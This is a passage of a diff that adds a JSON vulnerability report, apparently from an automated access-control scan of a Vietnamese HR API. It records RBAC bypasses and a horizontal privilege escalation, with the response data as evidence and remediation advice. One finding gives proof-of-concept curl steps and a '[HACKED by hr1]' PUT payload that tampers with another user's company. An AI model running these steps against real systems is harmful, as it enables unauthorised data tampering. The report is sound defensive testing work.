+                  "id": 20,
+                  "name": "Test Company from HR",
+                  "description": "This should not be allowed",
+                  "address": "Test Address",
+                  "logo": null,
+                  "createdAt": "2025-12-17T14:59:11.172998Z",
+                  "updatedAt": null,
+                  "createdBy": "hr1@gmail.com",
+                  "updatedBy": null
+                }
+              ]
+            }
+          },
+          "attacker_response": {
+            "statusCode": 200,
+            "error": null,
+            "message": "Fetch companies",
+            "data": {
+              "meta": {
+                "page": 1,
+                "pageSize": 20,
+                "pages": 2,
+                "total": 28
+              },
+              "result": [
+                {
+                  "id": 1,
+                  "name": "[HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] T\u00ean c\u00f4ng ty m\u1edbi - \u0111\u00e3 b\u1ecb attacker s\u1eeda (Company ID: 1)",
+                  "description": "\ud83d\udd34 Company \u0111\u00e3 b\u1ecb hr1 s\u1eeda th\u00e0nh c\u00f4ng - HPE vulnerability!",
+                  "address": "\u0110\u1ecba ch\u1ec9 m\u1edbi - Modified by hr1",
+                  "logo": "https://hacked-logo.com/pwned.png",
+                  "createdAt": "2025-12-17T12:26:46.704976Z",
+                  "updatedAt": "2025-12-18T01:33:20.409084Z",
+                  "createdBy": "",
+                  "updatedBy": "hr1@gmail.com"
+                },
+                {
+                  "id": 2,
+                  "name": "T\u00ean c\u00f4ng ty m\u1edbi - \u0111\u00e3 b\u1ecb attacker s\u1eeda (Company ID: 2)",
+                  "description": "M\u00f4 t\u1ea3 m\u1edbi - TEST HPE",
+                  "address": "\u0110\u1ecba ch\u1ec9 m\u1edbi - TEST",
+                  "logo": "https://logo-test.com/test.png",
+                  "createdAt": "2025-12-17T12:26:46.717381Z",
+                  "updatedAt": "2025-12-17T13:19:27.525702Z",
+                  "createdBy": "",
+                  "updatedBy": "user1@gmail.com"
+                },
+                {
+                  "id": 3,
+                  "name": "T\u00ean c\u00f4ng ty m\u1edbi - \u0111\u00e3 b\u1ecb attacker s\u1eeda (Company ID: 3)",
+                  "description": "M\u00f4 t\u1ea3 m\u1edbi - TEST HPE",
+                  "address": "\u0110\u1ecba ch\u1ec9 m\u1edbi - TEST",
+                  "logo": "https://logo-test.com/test.png",
+                  "createdAt": "2025-12-17T12:26:46.718080Z",
+                  "updatedAt": "2025-12-17T13:19:27.678593Z",
+                  "createdBy": "",
+                  "updatedBy": "user1@gmail.com"
+                },
+                {
+                  "id": 4,
+                  "name": "Global Systems",
+                  "description": "H\u1ec7 th\u1ed1ng to\u00e0n c\u1ea7u",
+                  "address": "H\u1ea3i Ph\u00f2ng",
+                  "logo": "https://picsum.photos/200/200?random=4",
+                  "createdAt": "2025-12-17T12:26:46.718080Z",
+                  "updatedAt": null,
+                  "createdBy": "",
+                  "updatedBy": null
+                },
+                {
+                  "id": 5,
+                  "name": "Future Tech",
+                  "description": "C\u00f4ng ngh\u1ec7 t\u01b0\u01a1ng lai",
+                  "address": "C\u1ea7n Th\u01a1",
+                  "logo": "https://picsum.photos/200/200?random=5",
+                  "createdAt": "2025-12-17T12:26:46.718080Z",
+                  "updatedAt": null,
+                  "createdBy": "",
+                  "updatedBy": null
+                },
+                {
+                  "id": 6,
+                  "name": "Test Company from HR",
+                  "description": "This should not be allowed",
+                  "address": "Test Address",
+                  "logo": null,
+                  "createdAt": "2025-12-17T12:31:47.016391Z",
+                  "updatedAt": null,
+                  "createdBy": "hr1@gmail.com",
+                  "updatedBy": null
+                },
+                {
+                  "id": 7,
+                  "name": "Test Company from HR",
+                  "description": "This should not be allowed",
+                  "address": "Test Address",
+                  "logo": null,
+                  "createdAt": "2025-12-17T12:43:53.758348Z",
+                  "updatedAt": null,
+                  "createdBy": "hr1@gmail.com",
+                  "updatedBy": null
+                },
+                {
+                  "id": 8,
+                  "name": "Test Company from HR",
+                  "description": "This should not be allowed",
+                  "address": "Test Address",
+                  "logo": null,
+                  "createdAt": "2025-12-17T12:56:49.259693Z",
+                  "updatedAt": null,
+                  "createdBy": "hr1@gmail.com",
+                  "updatedBy": null
+                },
+                {
+                  "id": 9,
+                  "name": "Test Company from HR",
+                  "description": "This should not be allowed",
+                  "address": "Test Address",
+                  "logo": null,
+                  "createdAt": "2025-12-17T13:10:44.659869Z",
+                  "updatedAt": null,
+                  "createdBy": "hr1@gmail.com",
+                  "updatedBy": null
+                },
+                {
+                  "id": 10,
+                  "name": "Test Company from HR",
+                  "description": "This should not be allowed",
+                  "address": "Test Address",
+                  "logo": null,
+                  "createdAt": "2025-12-17T13:19:30.402815Z",
+                  "updatedAt": null,
+                  "createdBy": "hr2@gmail.com",
+                  "updatedBy": null
+                },
+                {
+                  "id": 11,
+                  "name": "Test Company from HR",
+                  "description": "This should not be allowed",
+                  "address": "Test Address",
+                  "logo": null,
+                  "createdAt": "2025-12-17T13:25:50.288987Z",
+                  "updatedAt": null,
+                  "createdBy": "hr1@gmail.com",
+                  "updatedBy": null
+                },
+                {
+                  "id": 12,
+                  "name": "Test Company from HR",
+                  "description": "This should not be allowed",
+                  "address": "Test Address",
+                  "logo": null,
+                  "createdAt": "2025-12-17T13:33:25.446449Z",
+                  "updatedAt": null,
+                  "createdBy": "hr1@gmail.com",
+                  "updatedBy": null
+                },
+                {
+                  "id": 13,
+                  "name": "Test Company from HR",
+                  "description": "This should not be allowed",
+                  "address": "Test Address",
+                  "logo": null,
+                  "createdAt": "2025-12-17T13:44:17.294456Z",
+                  "updatedAt": null,
+                  "createdBy": "hr1@gmail.com",
+                  "updatedBy": null
+                },
+                {
+                  "id": 14,
+                  "name": "Test Company from HR",
+                  "description": "This should not be allowed",
+                  "address": "Test Address",
+                  "logo": null,
+                  "createdAt": "2025-12-17T13:59:32.415730Z",
+                  "updatedAt": null,
+                  "createdBy": "hr1@gmail.com",
+                  "updatedBy": null
+                },
+                {
+                  "id": 15,
+                  "name": "Test Company from HR",
+                  "description": "This should not be allowed",
+                  "address": "Test Address",
+                  "logo": null,
+                  "createdAt": "2025-12-17T14:09:45.811715Z",
+                  "updatedAt": null,
+                  "createdBy": "hr1@gmail.com",
+                  "updatedBy": null
+                },
+                {
+                  "id": 16,
+                  "name": "Test Company from HR",
+                  "description": "This should not be allowed",
+                  "address": "Test Address",
+                  "logo": null,
+                  "createdAt": "2025-12-17T14:21:10.678523Z",
+                  "updatedAt": null,
+                  "createdBy": "hr1@gmail.com",
+                  "updatedBy": null
+                },
+                {
+                  "id": 17,
+                  "name": "Test Company from HR",
+                  "description": "This should not be allowed",
+                  "address": "Test Address",
+                  "logo": null,
+                  "createdAt": "2025-12-17T14:29:45.171553Z",
+                  "updatedAt": null,
+                  "createdBy": "hr1@gmail.com",
+                  "updatedBy": null
+                },
+                {
+                  "id": 18,
+                  "name": "Test Company from HR",
+                  "description": "This should not be allowed",
+                  "address": "Test Address",
+                  "logo": null,
+                  "createdAt": "2025-12-17T14:39:42.516536Z",
+                  "updatedAt": null,
+                  "createdBy": "hr1@gmail.com",
+                  "updatedBy": null
+                },
+                {
+                  "id": 19,
+                  "name": "Test Company from HR",
+                  "description": "This should not be allowed",
+                  "address": "Test Address",
+                  "logo": null,
+                  "createdAt": "2025-12-17T14:48:47.755648Z",
+                  "updatedAt": null,
+                  "createdBy": "hr1@gmail.com",
+                  "updatedBy": null
+                },
+                {
+                  "id": 20,
+                  "name": "Test Company from HR",
+                  "description": "This should not be allowed",
+                  "address": "Test Address",
+                  "logo": null,
+                  "createdAt": "2025-12-17T14:59:11.172998Z",
+                  "updatedAt": null,
+                  "createdBy": "hr1@gmail.com",
+                  "updatedBy": null
+                }
+              ]
+            }
+          }
+        }
+      },
+      {
+        "vulnerability": "Vertical Privilege Escalation / RBAC Bypass",
+        "type": "RBAC_BYPASS",
+        "severity": "HIGH",
+        "endpoint": "/api/v1/users",
+        "method": "GET",
+        "role": "Role: user (kh\u00f4ng c\u00f3 permission)",
+        "expected": "Role 'user' KH\u00d4NG N\u00caN c\u00f3 quy\u1ec1n GET /api/v1/users (HTTP 403)",
+        "actual": "Role 'user' \u0110\u00c3 truy c\u1eadp TH\u00c0NH C\u00d4NG endpoint (HTTP 200)",
+        "evidence": "Request: GET /api/v1/users v\u1edbi token role 'user'\nResponse: HTTP 200\nPermission check: FAILED - Role kh\u00f4ng c\u00f3 quy\u1ec1n nh\u01b0ng v\u1eabn access \u0111\u01b0\u1ee3c",
+        "description": "L\u1ed6 H\u1ed4NG PH\u00c2N QUY\u1ec0N: Role 'user' kh\u00f4ng c\u00f3 permission \u0111\u1ec3 GET /api/v1/users theo c\u1ea5u h\u00ecnh RBAC, nh\u01b0ng API v\u1eabn cho ph\u00e9p truy c\u1eadp (HTTP 200). \u0110\u00e2y l\u00e0 l\u1ed7 h\u1ed5ng Vertical Privilege Escalation - user v\u1edbi quy\u1ec1n th\u1ea5p c\u00f3 th\u1ec3 th\u1ef1c hi\u1ec7n h\u00e0nh \u0111\u1ed9ng c\u1ee7a admin. Attacker c\u00f3 th\u1ec3 khai th\u00e1c \u0111\u1ec3 truy c\u1eadp ch\u1ee9c n\u0103ng b\u1ecb h\u1ea1n ch\u1ebf.",
+        "remediation": "KH\u1ea8N C\u1ea4P: Implement Role-Based Access Control cho GET /api/v1/users:\n1. Ki\u1ec3m tra permissions c\u1ee7a current user t\u1eeb JWT token\n2. Verify role 'user' KH\u00d4NG C\u00d3 quy\u1ec1n GET tr\u00ean endpoint n\u00e0y\n3. Return HTTP 403 Forbidden n\u1ebfu role kh\u00f4ng c\u00f3 permission\n4. S\u1eed d\u1ee5ng @PreAuthorize annotation ho\u1eb7c SecurityFilterChain\nV\u00ed d\u1ee5: @PreAuthorize(\"hasAnyRole('ADMIN', 'MANAGER')\") cho method n\u00e0y",
+        "details": {
+          "role": "user",
+          "method": "GET",
+          "endpoint": "/api/v1/users",
+          "expected_access": false,
+          "actual_access": true,
+          "expected_status": "403 Forbidden",
+          "actual_status": 200,
+          "response_preview": "{\n  \"statusCode\": 200,\n  \"error\": null,\n  \"message\": \"fetch all users\",\n  \"data\": {\n    \"meta\": {\n      \"page\": 1,\n      \"pageSize\": 20,\n      \"pages\": 1,\n      \"total\": 14\n    },\n    \"result\": [\n      {\n        \"id\": 1,\n        \"email\": \"admin@gmail.com\",\n        \"name\": \"I'm super admin\",\n        \"gender\": \"MALE\",\n        \"address\": \"hn\",\n        \"age\": 25,\n        \"updatedAt\": \"2025-12-18T01:35:01.549517Z\",\n        \"createdAt\": \"2025-12-17T12:26:46.701872Z\",\n        \"company\": null,\n        \""
+        }
+      },
+      {
+        "vulnerability": "Vertical Privilege Escalation / RBAC Bypass",
+        "type": "RBAC_BYPASS",
+        "severity": "HIGH",
+        "endpoint": "/api/v1/roles",
+        "method": "GET",
+        "role": "Role: user (kh\u00f4ng c\u00f3 permission)",
+        "expected": "Role 'user' KH\u00d4NG N\u00caN c\u00f3 quy\u1ec1n GET /api/v1/roles (HTTP 403)",
+        "actual": "Role 'user' \u0110\u00c3 truy c\u1eadp TH\u00c0NH C\u00d4NG endpoint (HTTP 200)",
+        "evidence": "Request: GET /api/v1/roles v\u1edbi token role 'user'\nResponse: HTTP 200\nPermission check: FAILED - Role kh\u00f4ng c\u00f3 quy\u1ec1n nh\u01b0ng v\u1eabn access \u0111\u01b0\u1ee3c",
+        "description": "L\u1ed6 H\u1ed4NG PH\u00c2N QUY\u1ec0N: Role 'user' kh\u00f4ng c\u00f3 permission \u0111\u1ec3 GET /api/v1/roles theo c\u1ea5u h\u00ecnh RBAC, nh\u01b0ng API v\u1eabn cho ph\u00e9p truy c\u1eadp (HTTP 200). \u0110\u00e2y l\u00e0 l\u1ed7 h\u1ed5ng Vertical Privilege Escalation - user v\u1edbi quy\u1ec1n th\u1ea5p c\u00f3 th\u1ec3 th\u1ef1c hi\u1ec7n h\u00e0nh \u0111\u1ed9ng c\u1ee7a admin. Attacker c\u00f3 th\u1ec3 khai th\u00e1c \u0111\u1ec3 truy c\u1eadp ch\u1ee9c n\u0103ng b\u1ecb h\u1ea1n ch\u1ebf.",
+        "remediation": "KH\u1ea8N C\u1ea4P: Implement Role-Based Access Control cho GET /api/v1/roles:\n1. Ki\u1ec3m tra permissions c\u1ee7a current user t\u1eeb JWT token\n2. Verify role 'user' KH\u00d4NG C\u00d3 quy\u1ec1n GET tr\u00ean endpoint n\u00e0y\n3. Return HTTP 403 Forbidden n\u1ebfu role kh\u00f4ng c\u00f3 permission\n4. S\u1eed d\u1ee5ng @PreAuthorize annotation ho\u1eb7c SecurityFilterChain\nV\u00ed d\u1ee5: @PreAuthorize(\"hasAnyRole('ADMIN', 'MANAGER')\") cho method n\u00e0y",
+        "details": {
+          "role": "user",
+          "method": "GET",
+          "endpoint": "/api/v1/roles",
+          "expected_access": false,
+          "actual_access": true,
+          "expected_status": "403 Forbidden",
+          "actual_status": 200,
+          "response_preview": "{\n  \"statusCode\": 200,\n  \"error\": null,\n  \"message\": \"Fetch roles\",\n  \"data\": {\n    \"meta\": {\n      \"page\": 1,\n      \"pageSize\": 20,\n      \"pages\": 1,\n      \"total\": 3\n    },\n    \"result\": [\n      {\n        \"id\": 1,\n        \"name\": \"SUPER_ADMIN\",\n        \"description\": \"Admin th\u00ec full permissions\",\n        \"active\": true,\n        \"createdAt\": \"2025-12-17T12:26:46.533314Z\",\n        \"updatedAt\": null,\n        \"createdBy\": \"\",\n        \"updatedBy\": null,\n        \"permissions\": [\n          {\n        "
+        }
+      },
+      {
+        "vulnerability": "Vertical Privilege Escalation / RBAC Bypass",
+        "type": "RBAC_BYPASS",
+        "severity": "HIGH",
+        "endpoint": "/api/v1/permissions",
+        "method": "GET",
+        "role": "Role: user (kh\u00f4ng c\u00f3 permission)",
+        "expected": "Role 'user' KH\u00d4NG N\u00caN c\u00f3 quy\u1ec1n GET /api/v1/permissions (HTTP 403)",
+        "actual": "Role 'user' \u0110\u00c3 truy c\u1eadp TH\u00c0NH C\u00d4NG endpoint (HTTP 200)",
+        "evidence": "Request: GET /api/v1/permissions v\u1edbi token role 'user'\nResponse: HTTP 200\nPermission check: FAILED - Role kh\u00f4ng c\u00f3 quy\u1ec1n nh\u01b0ng v\u1eabn access \u0111\u01b0\u1ee3c",
+        "description": "L\u1ed6 H\u1ed4NG PH\u00c2N QUY\u1ec0N: Role 'user' kh\u00f4ng c\u00f3 permission \u0111\u1ec3 GET /api/v1/permissions theo c\u1ea5u h\u00ecnh RBAC, nh\u01b0ng API v\u1eabn cho ph\u00e9p truy c\u1eadp (HTTP 200). \u0110\u00e2y l\u00e0 l\u1ed7 h\u1ed5ng Vertical Privilege Escalation - user v\u1edbi quy\u1ec1n th\u1ea5p c\u00f3 th\u1ec3 th\u1ef1c hi\u1ec7n h\u00e0nh \u0111\u1ed9ng c\u1ee7a admin. Attacker c\u00f3 th\u1ec3 khai th\u00e1c \u0111\u1ec3 truy c\u1eadp ch\u1ee9c n\u0103ng b\u1ecb h\u1ea1n ch\u1ebf.",
+        "remediation": "KH\u1ea8N C\u1ea4P: Implement Role-Based Access Control cho GET /api/v1/permissions:\n1. Ki\u1ec3m tra permissions c\u1ee7a current user t\u1eeb JWT token\n2. Verify role 'user' KH\u00d4NG C\u00d3 quy\u1ec1n GET tr\u00ean endpoint n\u00e0y\n3. Return HTTP 403 Forbidden n\u1ebfu role kh\u00f4ng c\u00f3 permission\n4. S\u1eed d\u1ee5ng @PreAuthorize annotation ho\u1eb7c SecurityFilterChain\nV\u00ed d\u1ee5: @PreAuthorize(\"hasAnyRole('ADMIN', 'MANAGER')\") cho method n\u00e0y",
+        "details": {
+          "role": "user",
+          "method": "GET",
+          "endpoint": "/api/v1/permissions",
+          "expected_access": false,
+          "actual_access": true,
+          "expected_status": "403 Forbidden",
+          "actual_status": 200,
+          "response_preview": "{\n  \"statusCode\": 200,\n  \"error\": null,\n  \"message\": \"Fetch permissions\",\n  \"data\": {\n    \"meta\": {\n      \"page\": 1,\n      \"pageSize\": 20,\n      \"pages\": 2,\n      \"total\": 37\n    },\n    \"result\": [\n      {\n        \"id\": 1,\n        \"name\": \"Create a company\",\n        \"apiPath\": \"/api/v1/companies\",\n        \"method\": \"POST\",\n        \"module\": \"COMPANIES\",\n        \"createdAt\": \"2025-12-17T12:26:46.387670Z\",\n        \"updatedAt\": null,\n        \"createdBy\": \"\",\n        \"updatedBy\": null\n      },\n     "
+        }
+      },
+      {
+        "type": "RBAC_BYPASS",
+        "severity": "HIGH",
+        "endpoint": "POST /api/v1/companies",
+        "description": "HR c\u00f3 th\u1ec3 t\u1ea1o company (vi ph\u1ea1m quy t\u1eafc ph\u00e2n quy\u1ec1n)",
+        "details": {
+          "role": "hr",
+          "expected_access": false,
+          "actual_access": true,
+          "expected_status": "403 Forbidden - HR kh\u00f4ng \u0111\u01b0\u1ee3c ph\u00e9p t\u1ea1o company",
+          "actual_status": "201 - HR c\u00f3 th\u1ec3 t\u1ea1o company",
+          "rule_violated": "HR_CANNOT_CREATE_COMPANY"
+        },
+        "evidence": {
+          "request": "POST /api/v1/companies",
+          "request_body": {
+            "name": "Test Company from HR",
+            "description": "This should not be allowed",
+            "address": "Test Address"
+          },
+          "response_status": 201,
+          "response_body": "{\n  \"statusCode\": 201,\n  \"error\": null,\n  \"message\": \"CALL API SUCCESS\",\n  \"data\": {\n    \"id\": 29,\n    \"name\": \"Test Company from HR\",\n    \"description\": \"This should not be allowed\",\n    \"address\": \"Test Address\",\n    \"logo\": null,\n    \"createdAt\": \"2025-12-18T01:36:19.716739700Z\",\n    \"updatedAt\": null,\n    \"createdBy\": \"hr1@gmail.com\",\n    \"updatedBy\": null\n  }\n}"
+        }
+      },
+      {
+        "type": "HORIZONTAL_PRIVILEGE_ESCALATION",
+        "severity": "CRITICAL",
+        "endpoint": "PUT /api/v1/companies",
+        "vulnerable_endpoint_pattern": "PUT /api/v1/companies",
+        "method": "PUT",
+        "description": "\ud83d\udd34 HORIZONTAL PRIVILEGE ESCALATION: hr1 c\u00f3 th\u1ec3 s\u1eeda company c\u1ee7a hr2 (Broken Access Control)",
+        "role": "HR (hr1)",
+        "expected": "hr1 KH\u00d4NG N\u00caN s\u1eeda \u0111\u01b0\u1ee3c company c\u1ee7a hr2 \u2192 Expect HTTP 403 Forbidden",
+        "actual": "hr1 \u0110\u00c3 S\u1eecA TH\u00c0NH C\u00d4NG company c\u1ee7a hr2 \u2192 Got HTTP 200 \u2713",
+        "evidence": "\ud83d\udd0d Evidence of vulnerability:\n\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\nAttacker: hr1 (using their valid JWT token)\nVictim: hr2\nTarget Company ID: 1\nOriginal Name: [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] T\u00ean c\u00f4ng ty m\u1edbi - \u0111\u00e3 b\u1ecb attacker s\u1eeda (Company ID: 1)\nRequest: PUT /api/v1/companies\nPayload: {\n  \"id\": 1,\n  \"name\": \"[HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] T\\u00ean c\\u00f4ng ty m\\u1edbi - \\u0111\\u00e3 b\\u1ecb attacker s\\u1eeda (Company ID: 1)\",\n  \"description\": \"\\ud83d\\udd34 Company \\u0111\\u00e3 b\\u1ecb hr1 s\\u1eeda th\\u00e0nh c\\u00f4ng - HPE vulnerability!\",\n  \"address\": \"\\u0110\\u1ecba ch\\u1ec9 m\\u1edbi - Modified by hr1\",\n  \"logo\": \"https://hacked-logo.com/pwned.png\"\n}\n\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\nResponse Status: HTTP 200 \u2713 SUCCESS (SHOULD BE 403!)\nResponse Body: {\n  \"statusCode\": 200,\n  \"error\": null,\n  \"message\": \"CALL API SUCCESS\",\n  \"data\": {\n    \"id\": 1,\n    \"name\": \"[HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] T\u00ean c\u00f4ng ty m\n\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\n\ud83d\udd34 API KH\u00d4NG KI\u1ec2M TRA OWNERSHIP - CHO PH\u00c9P HR1 S\u1eecA COMPANY C\u1ee6A HR2!\n\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501\u2501",
+        "attack_scenario": "\n\u2554\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2557\n\u2551          K\u1ecaCH B\u1ea2N T\u1ea4N C\u00d4NG CHI TI\u1ebeT (Attack Scenario)        \u2551\n\u255a\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u255d\n\n1\ufe0f\u20e3  Attacker (hr1) \u0111\u0103ng nh\u1eadp h\u1ee3p l\u1ec7 v\u00e0 l\u1ea5y JWT token\n2\ufe0f\u20e3  Attacker g\u1ecdi GET /api/v1/companies \u0111\u1ec3 xem t\u1ea5t c\u1ea3 companies\n3\ufe0f\u20e3  Attacker t\u00ecm \u0111\u01b0\u1ee3c company_id c\u1ee7a hr2: 1\n4\ufe0f\u20e3  Attacker chu\u1ea9n b\u1ecb payload PUT v\u1edbi company_id c\u1ee7a victim\n5\ufe0f\u20e3  Attacker g\u1eedi PUT /api/v1/companies v\u1edbi token c\u1ee7a m\u00ecnh\n6\ufe0f\u20e3  API KH\u00d4NG KI\u1ec2M TRA ownership \u2192 Tr\u1ea3 v\u1ec1 HTTP 200\n7\ufe0f\u20e3  Company c\u1ee7a hr2 \u0111\u00e3 b\u1ecb hr1 thay \u0111\u1ed5i th\u00e0nh c\u00f4ng! \u2713\n\n\ud83d\udd34 T\u00e1c \u0111\u1ed9ng: Attacker c\u00f3 th\u1ec3 s\u1eeda \u0111\u1ed5i d\u1eef li\u1ec7u c\u1ee7a users kh\u00e1c c\u00f9ng role\n\ud83d\udd34 Risk: Data tampering, business logic bypass, reputation damage\n                            ",
+        "exploitation_steps": "\n\u2554\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2557\n\u2551              C\u00c1C B\u01af\u1edaC KHAI TH\u00c1C L\u1ed6 H\u1ed4NG (PoC)                \u2551\n\u255a\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u255d\n\n\u2192 B\u01b0\u1edbc 1: Login v\u1edbi hr1 credentials\n   curl -X POST /api/v1/auth/login -d '{\"username\":\"hr1\",\"password\":\"...\"}'\n   \n\u2192 B\u01b0\u1edbc 2: Extract JWT token t\u1eeb response\n\n\u2192 B\u01b0\u1edbc 3: GET companies \u0111\u1ec3 t\u00ecm target\n   curl -H \"Authorization: Bearer <hr1_token>\" /api/v1/companies\n   \n\u2192 B\u01b0\u1edbc 4: Ch\u1ecdn company_id c\u1ee7a hr2: 1\n\n\u2192 B\u01b0\u1edbc 5: Craft malicious PUT request\n   curl -X PUT /api/v1/companies \\\n        -H \"Authorization: Bearer <hr1_token>\" \\\n        -d '{\"id\":1,\"name\":\"HACKED\",\"description\":\"Pwned by hr1\"}'\n        \n\u2192 B\u01b0\u1edbc 6: API tr\u1ea3 v\u1ec1 HTTP 200 \u2192 SUCCESS! \u2713\n   Company c\u1ee7a hr2 \u0111\u00e3 b\u1ecb s\u1eeda \u0111\u1ed5i!\n\n\ud83c\udfaf K\u1ebft qu\u1ea3: hr1 c\u00f3 th\u1ec3 s\u1eeda company c\u1ee7a b\u1ea5t k\u1ef3 HR n\u00e0o kh\u00e1c!\n                            ",
+        "remediation": "\n\u2554\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2557\n\u2551                     C\u00c1CH KH\u1eaeC PH\u1ee4C                            \u2551\n\u255a\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u2550\u255d\n\n\ud83d\udd27 Backend: Implement Ownership Check trong PUT /api/v1/companies\n\n1. Extract user info t\u1eeb JWT token\n2. Verify current user OWNS the company_id trong request\n3. Reject n\u1ebfu kh\u00f4ng ph\u1ea3i owner:\n\n```java\n@PutMapping(\"/companies\")\npublic ResponseEntity<?> updateCompany(@RequestBody Company company, \n                                       Authentication auth) {\n    User currentUser = getCurrentUser(auth);\n    Company existingCompany = companyRepository.findById(company.getId());\n    \n    // \u2713 OWNERSHIP CHECK - CRITICAL!\n    if (!existingCompany.getCreatedBy().equals(currentUser.getEmail())) {\n        throw new ForbiddenException(\"You can only update your own company\");\n    }\n    \n    // Proceed with update...\n}\n```\n\n\ud83d\udd12 Security Rules:\n   - M\u1ed7i HR CH\u1ec8 \u0111\u01b0\u1ee3c s\u1eeda company c\u1ee7a CH\u00cdNH M\u00ccNH\n   - Check createdBy field ho\u1eb7c user-company relationship\n   - Return 403 Forbidden n\u1ebfu kh\u00f4ng ph\u1ea3i owner\n   - Log attempts \u0111\u1ec3 detect attack patterns\n                            ",
+        "details": {
+          "attacker_user": "hr1",
+          "victim_user": "hr2",
+          "victim_company_id": 1,
+          "victim_company_name": "[HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] T\u00ean c\u00f4ng ty m\u1edbi - \u0111\u00e3 b\u1ecb attacker s\u1eeda (Company ID: 1)",
+          "victim_company_owner": "",
+          "method": "PUT",
+          "endpoint": "/api/v1/companies",
+          "expected_access": false,
+          "actual_access": true,
+          "expected_status": "403 Forbidden",
+          "actual_status": 200,
+          "payload": {
+            "id": 1,
